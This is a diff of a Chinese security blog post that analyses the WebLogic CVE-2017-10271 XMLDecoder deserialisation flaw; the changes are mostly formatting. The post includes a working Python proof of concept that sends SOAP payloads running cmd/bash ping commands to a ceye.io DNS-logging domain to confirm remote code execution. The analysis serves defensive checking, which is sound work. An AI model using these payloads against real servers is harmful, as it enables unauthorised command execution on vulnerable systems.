@@ -116,30 +116,37 @@
 <p>目前已发现大量攻击者利用这些漏洞入侵服务器后，投放木马进行挖矿。攻击者通过 WebLogic 反序列化漏洞执行系统命令，远程下载恶意脚本，随后恶意脚本主动连接攻击者网站下载挖矿木马进行挖矿。</p>
 <p>下面是针对 CVE-2017-10271 的漏洞分析。</p>
 <p><strong><em>漏洞分析</em></strong></p>
-<p>漏洞的利用点在 wls-wsat 这个 war 文件提供的 web service 服务上，根据文件内的 web.xml 内容可以看到一共存在八个可攻击点：分别为 CoordinatorPortType，CoordinatorPortType11，RegistrationPortTypeRPC，RegistrationPortTypeRPC11，ParticipantPortType，ParticipantPortType11，RegistrationRequesterPortType，RegistrationRequesterPortType11。
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/weblogic/weblogic-rce-1.png" alt="weblogic-rce-1" /></div></p>
+<p>漏洞的利用点在 wls-wsat 这个 war 文件提供的 web service 服务上，根据文件内的 web.xml 内容可以看到一共存在八个可攻击点：分别为 CoordinatorPortType，CoordinatorPortType11，RegistrationPortTypeRPC，RegistrationPortTypeRPC11，ParticipantPortType，ParticipantPortType11，RegistrationRequesterPortType，RegistrationRequesterPortType11。</p>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/weblogic/weblogic-rce-1.png" alt="weblogic-rce-1" /></div>
+
 <p>这些 servlet 接受客户端传来的 XML 格式的 POST 数据包，然后将数据包交由 weblogic.jar 中的 WorkContextServerTube 类进行处理，该类位于 weblogic.wsee.jaxws.workcontext 中。</p>
-<p>WorkContextServerTube 类使用 processRequest 方法对 POST 数据包中的 XML 数据进行解析：
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/weblogic/weblogic-rce-2.png" alt="weblogic-rce-2" /></div></p>
-<p>localHeader1 变量为 XML 数据中 &lt;work:WorkContext&gt;…&lt;/work:WorkContext&gt; 标签内的内容。该部分内容被传入到 readHeaderOld 函数中，该函数源码如下：
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/weblogic/weblogic-rce-3.png" alt="weblogic-rce-3" /></div></p>
+<p>WorkContextServerTube 类使用 processRequest 方法对 POST 数据包中的 XML 数据进行解析：</p>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/weblogic/weblogic-rce-2.png" alt="weblogic-rce-2" /></div>
+
+<p>localHeader1 变量为 XML 数据中 &lt;work:WorkContext&gt;…&lt;/work:WorkContext&gt; 标签内的内容。该部分内容被传入到 readHeaderOld 函数中，该函数源码如下：</p>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/weblogic/weblogic-rce-3.png" alt="weblogic-rce-3" /></div>
+
 <p>此时 ByteArrayInputStream(localByteArrayOutputStream.toByteArray()) 为可执行的 XML 内容，该内容被传递到 WorkContextXmlInputAdapter() 类的 XMLDecoder. readObject() 方法，从而导致反序列过程中的代码执行。</p>
 <p><strong><em>漏洞验证</em></strong></p>
-<p>搭建 WebLogic Server，确认其可以被正常访问。
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/weblogic/weblogic-rce-4.png" alt="weblogic-rce-4" /></div></p>
-<p>将浏览器代理到 BurpSuite，访问 /wls-wsat/CoordinatorPortType 页面，修改数据包为 POST 数据包，Content-type 为 text/xml，POST 数据填充为漏洞利用 POC，如下：
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/weblogic/weblogic-rce-5.png" alt="weblogic-rce-5" /></div></p>
-<p>发送数据包，服务器成功弹出计算器。
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/weblogic/weblogic-rce-6.png" alt="weblogic-rce-6" /></div></p>
+<p>搭建 WebLogic Server，确认其可以被正常访问。</p>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/weblogic/weblogic-rce-4.png" alt="weblogic-rce-4" /></div>
+
+<p>将浏览器代理到 BurpSuite，访问 /wls-wsat/CoordinatorPortType 页面，修改数据包为 POST 数据包，Content-type 为 text/xml，POST 数据填充为漏洞利用 POC，如下：</p>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/weblogic/weblogic-rce-5.png" alt="weblogic-rce-5" /></div>
+
+<p>发送数据包，服务器成功弹出计算器。</p>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/weblogic/weblogic-rce-6.png" alt="weblogic-rce-6" /></div>
+
 <p><strong><em>漏洞验证 POC</em></strong></p>
 <p>在脚本中修改 identifier 变量值为 <a href="http://ceye.io/profile">http://ceye.io/profile</a> 页面的 identifier(需注册账号)，脚本执行结束后在 <a href="http://ceye.io/records/dns">http://ceye.io/records/dns</a> 页面查看结果。</p>
 <p>使用方法： python weblogic-rce.py ip:port</p>
-<p>如果存在如下图所示结果，说明存在漏洞。
-<div align="center"><img class="img-responsive" src="http://jenisec.nos-eastchina1.126.net/weblogic/weblogic-rce-7.png" alt="weblogic-rce-7" /></div></p>
-<div class="highlight"><pre><span></span><span class="c1"># coding:utf-8</span>
+<p>如果存在如下图所示结果，说明存在漏洞。</p>
+<div align="center"><img class="img-responsive" src="https://img.jenisec.org/weblogic/weblogic-rce-7.png" alt="weblogic-rce-7" /></div>
 
-<span class="kn">import</span> <span class="nn">requests</span>
-<span class="kn">import</span> <span class="nn">sys</span>
+<div class="highlight"><pre><span></span><code><span class="c1"># coding:utf-8</span>
+
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
 
 <span class="c1"># http://ceye.io/profile 页面的 identifier</span>
 <span class="n">identifier</span> <span class="o">=</span> <span class="s1">&#39;&#39;</span>
@@ -150,7 +157,7 @@
     <span class="s1">&#39;Content-Type&#39;</span><span class="p">:</span> <span class="s1">&#39;text/xml;charset=UTF-8&#39;</span>
     <span class="p">}</span>
 
-<span class="k">def</span> <span class="nf">check</span><span class="p">(</span><span class="n">target</span><span class="p">):</span>
+<span class="k">def</span><span class="w"> </span><span class="nf">check</span><span class="p">(</span><span class="n">target</span><span class="p">):</span>
     <span class="n">ip</span> <span class="o">=</span> <span class="n">target</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s1">&#39;:&#39;</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span>
     <span class="n">port</span> <span class="o">=</span> <span class="n">target</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s1">&#39;:&#39;</span><span class="p">)[</span><span class="mi">1</span><span class="p">]</span>
     <span class="n">url</span> <span class="o">=</span> <span class="s1">&#39;http://&#39;</span> <span class="o">+</span> <span class="n">target</span> <span class="o">+</span> <span class="s1">&#39;/wls-wsat/CoordinatorPortType&#39;</span>
@@ -168,7 +175,7 @@
 <span class="s1">                  &lt;string&gt;/c&lt;/string&gt;</span>
 <span class="s1">                &lt;/void&gt;</span>
 <span class="s1">                &lt;void index=&quot;2&quot;&gt;</span>
-<span class="s1">                  &lt;string&gt;ping {ip}_{port}.{identifier} -n 2&lt;/string&gt;</span>
+<span class="s1">                  &lt;string&gt;ping </span><span class="si">{ip}</span><span class="s1">_</span><span class="si">{port}</span><span class="s1">.</span><span class="si">{identifier}</span><span class="s1"> -n 2&lt;/string&gt;</span>
 <span class="s1">                &lt;/void&gt;</span>
 <span class="s1">              &lt;/array&gt;</span>
 <span class="s1">              &lt;void method=&quot;start&quot;/&gt;</span>
@@ -193,7 +200,7 @@
 <span class="s1">                  &lt;string&gt;-c&lt;/string&gt;</span>
 <span class="s1">                &lt;/void&gt;</span>
 <span class="s1">                &lt;void index=&quot;2&quot;&gt;</span>
-<span class="s1">                  &lt;string&gt;&amp;quot;ping {ip}_{port}.{identifier} -c 2&amp;quot;&lt;/string&gt;</span>
+<span class="s1">                  &lt;string&gt;&amp;quot;ping </span><span class="si">{ip}</span><span class="s1">_</span><span class="si">{port}</span><span class="s1">.</span><span class="si">{identifier}</span><span class="s1"> -c 2&amp;quot;&lt;/string&gt;</span>
 <span class="s1">                &lt;/void&gt;</span>
 <span class="s1">              &lt;/array&gt;</span>
 <span class="s1">              &lt;void method=&quot;start&quot;/&gt;</span>
@@ -205,22 +212,21 @@
 <span class="s1">    &lt;/soapenv:Envelope&gt;</span>
 <span class="s1">    &#39;&#39;&#39;</span><span class="o">.</span><span class="n">format</span><span class="p">(</span><span class="n">ip</span><span class="o">=</span><span class="n">ip</span><span class="p">,</span> <span class="n">port</span><span class="o">=</span><span class="n">port</span><span class="p">,</span> <span class="n">identifier</span><span class="o">=</span><span class="n">identifier</span><span class="p">)</span>
     <span class="k">try</span><span class="p">:</span>
-        <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">windows_post_str</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="n">headers</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">,</span> <span class="n">verify</span><span class="o">=</span><span class="bp">False</span><span class="p">)</span>
+        <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">windows_post_str</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="n">headers</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">,</span> <span class="n">verify</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
     <span class="k">except</span><span class="p">:</span>
         <span class="k">pass</span>
     <span class="k">try</span><span class="p">:</span>
-        <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">linux_post_str</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="n">headers</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">,</span> <span class="n">verify</span><span class="o">=</span><span class="bp">False</span><span class="p">)</span>
+        <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">linux_post_str</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="n">headers</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">,</span> <span class="n">verify</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
     <span class="k">except</span><span class="p">:</span>
         <span class="k">pass</span>
 
-<span class="k">def</span> <span class="nf">main</span><span class="p">():</span>
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
     <span class="n">target</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span>
     <span class="n">check</span><span class="p">(</span><span class="n">target</span><span class="p">)</span>
 
 <span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">&#39;__main__&#39;</span><span class="p">:</span>
     <span class="n">main</span><span class="p">()</span>
-</pre></div>
-
+</code></pre></div>
 
 <p><strong><em>参考</em></strong></p>
 <blockquote>
